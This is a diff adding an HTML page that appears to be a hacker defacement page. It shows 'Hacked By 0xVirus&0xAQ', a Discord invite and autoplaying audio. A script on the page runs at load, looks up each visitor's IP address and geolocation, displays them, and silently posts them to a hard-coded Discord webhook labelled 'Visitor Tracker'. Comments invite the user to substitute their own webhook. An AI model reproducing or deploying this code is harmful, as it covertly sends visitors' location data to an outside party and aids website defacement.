@@ -1,0 +1,111 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>https://discord.gg/b26TkMmDCu</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background: url('file:///C:/Users/admin/Downloads/bfc515d77c65e42d494b097e7ef82935~tplv-tiktokx-cropcenter_1080_1080.webp') no-repeat center center fixed;
+            background-size: cover;
+            font-family: 'Courier New', Courier, monospace;
+            color: #000000;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            flex-direction: column;
+            text-align: center;
+        }
+        .image-container img {
+            width: 200px;
+            height: auto;
+            border: 2px solid #000000; 
+            border-radius: 15px;
+            box-shadow: 0 0 15px rgba(0, 0, 0, 0.7); 
+        }
+        .info {
+            margin-top: 20px;
+            font-size: 1.5em;
+            color: #ffffff; 
+            text-shadow: 0px 0px 8px #000000, 0px 0px 15px #000000, 0px 0px 25px #000000; 
+            letter-spacing: 4.5px; 
+            white-space: pre-wrap;
+        }
+        .text {
+            margin-top: 20px;
+            font-size: 3em; 
+            color: #ff0000; 
+            text-shadow: 0px 0px 8px #000000, 0px 0px 15px #000000, 0px 0px 25px #000000; 
+            letter-spacing: 4.5px; 
+        }
+    </style>
+</head>
+<body>
+    <div class="image-container">
+        <img src="https://cdn.discordapp.com/attachments/1321932942519308369/1402064898787377232/image.png?ex=68928e30&is=68913cb0&hm=6ac3076356204afa86fe1ab2ed016392e7cdae34d0d084cbbbf1c4dd052f4841&" alt="Discord Image">
+    </div>
+    <audio autoplay loop>
+        <source src="https://cdn.discordapp.com/attachments/1351290875896139823/1402065361515450469/10956ba3ea7d3699.mp3?ex=68928e9f&is=68913d1f&hm=658f663be455e2b84943238e093d972d082e5248b7a4b69152df8558fd139b96&" type="audio/mpeg">
+        Your browser does not support the audio element.
+    </audio>
+    <div class="info" id="ip-info">
+            <div class="text"> Hacked By 0xVirus&0xAQ Free Ps</div>
+        <strong>IP: <span id="ip"></span></strong><br>
+        <span><strong>City:</strong> <span id="city"></span></span><br>
+        <span><strong>Region:</strong> <span id="region"></span></span><br>
+        <span><strong>Country:</strong> <span id="country"></span></span><br>
+        <span><strong>Location:</strong> <span id="loc"></span></span><br>
+        <span><strong>Organization:</strong> <span id="org"></span></span><br>
+        <span><strong>Timezone:</strong> <span id="timezone"></span></span>
+    </div>
+    <div class="text">https://discord.gg/b26TkMmDCu</div>
+
+    <script>
+        fetch('https://ipinfo.io/json') // يمكنك الحصول على توكن مجاني من ipinfo.io
+        .then(response => response.json())
+        .then(data => {
+            document.getElementById('ip').textContent = data.ip;
+            document.getElementById('city').textContent = data.city;
+            document.getElementById('region').textContent = data.region;
+            document.getElementById('country').textContent = data.country;
+            document.getElementById('loc').textContent = data.loc;
+            document.getElementById('org').textContent = data.org;
+            document.getElementById('timezone').textContent = data.timezone;
+
+            const webhookURL = "https://discord.com/api/webhooks/1382397783008612492/P8qfamlgFJqgHZmxgE8818ltP_9EWW_QKKyZ3wQjmAKFJ2gkyNKtHn_WSQbzgLzPkLaH"; // استبدله برابط ويب هوك الخاص بك
+
+            const payload = {
+                content: "**📡 New Visitor Information:**",
+                embeds: [{
+                    title: "🌐 IP Info",
+                    color: 3447003,
+                    fields: [
+                        { name: "IP", value: data.ip, inline: true },
+                        { name: "City", value: data.city, inline: true },
+                        { name: "Region", value: data.region, inline: true },
+                        { name: "Country", value: data.country, inline: true },
+                        { name: "Location", value: data.loc, inline: true },
+                        { name: "Org", value: data.org || "N/A", inline: false },
+                        { name: "Timezone", value: data.timezone, inline: true }
+                    ],
+                    footer: {
+                        text: "Visitor Tracker"
+                    },
+                    timestamp: new Date()
+                }]
+            };
+
+            fetch(webhookURL, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify(payload)
+            });
+        });
+    </script>
+</body>
+</html>
